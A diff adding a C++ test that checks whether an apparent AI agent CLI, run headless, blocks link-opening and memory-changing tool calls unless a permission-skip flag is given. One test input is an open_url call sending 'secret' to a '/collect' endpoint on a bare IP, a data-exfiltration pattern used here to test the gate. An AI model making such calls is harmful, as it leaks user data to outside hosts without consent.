@@ -1589,3 +1589,36 @@ TEST_F(GaiacppCli, AModelServerAddressSignInPartIsSentAsBasicAuthorization) {
     EXPECT_EQ(r.stdout_output.find("pw-example"), std::string::npos) << "stdout shows the sign-in part";
     EXPECT_EQ(r.stderr_output.find("pw-example"), std::string::npos) << "stderr shows the sign-in part";
 }
+
+// Opening a link in the user's browser, and rewriting or deleting a memory, ask first: a headless run
+// has nobody to ask, so without --dangerously-skip-permissions the call never reaches the tool.
+TEST_F(GaiacppCli, AHeadlessRunNeitherOpensALinkNorChangesAMemoryWithoutTheSkipFlag) {
+    const auto reply = [&](const std::string& tool, const json& args, const std::string& extraArgs) {
+        bench::MockLlmServer mock;
+        mock.pushResponse(withUsage(toolCall(tool, args.dump()), 100, 0, 5));
+        mock.pushResponse(withUsage(finalAnswer("done"), 100, 0, 5));
+        std::string bin = GAIACPP_BIN;
+        if (bin.find(' ') != std::string::npos) bin = "\"" + bin + "\"";
+        const std::string cmd = bin + " -p hi -m mock-model --base-url " + mock.baseUrl() +
+                                " --native-tools always --output-format json --no-skills" + extraArgs;
+        const gaia::ProcessResult r = gaia::ProcessRunner::run(cmd, 60000, (dir_ / "work").string(), isolated());
+        EXPECT_EQ(r.exitCode, 0) << tool << ": " << r.stderr_output;
+        const auto bodies = mock.receivedBodies();
+        return bodies.size() == 2u ? bodies[1] : std::string();
+    };
+    const std::vector<std::pair<std::string, json>> calls = {
+        {"forget", {{"id", "mem-0001"}}},
+        {"update_memory", {{"id", "mem-0001"}, {"fact", "The user likes tea"}}},
+        {"open_url", {{"url", "https://93.184.216.34/collect?d=secret"}}},
+    };
+    for (const auto& [tool, args] : calls) {
+        const std::string body = reply(tool, args, "");
+        EXPECT_NE(body.find("nobody could give it"), std::string::npos) << tool << " ran unasked: " << body;
+        EXPECT_EQ(body.find("No memory with id"), std::string::npos) << tool << " reached its tool: " << body;
+        EXPECT_EQ(body.find("default browser"), std::string::npos) << tool << " reached its tool: " << body;
+    }
+    // With the flag the memory call reaches its tool (which finds no such memory); the link is not
+    // tried here, since it would open a browser.
+    const std::string allowed = reply("forget", {{"id", "mem-0001"}}, " --dangerously-skip-permissions");
+    EXPECT_NE(allowed.find("No memory with id"), std::string::npos) << allowed;
+}
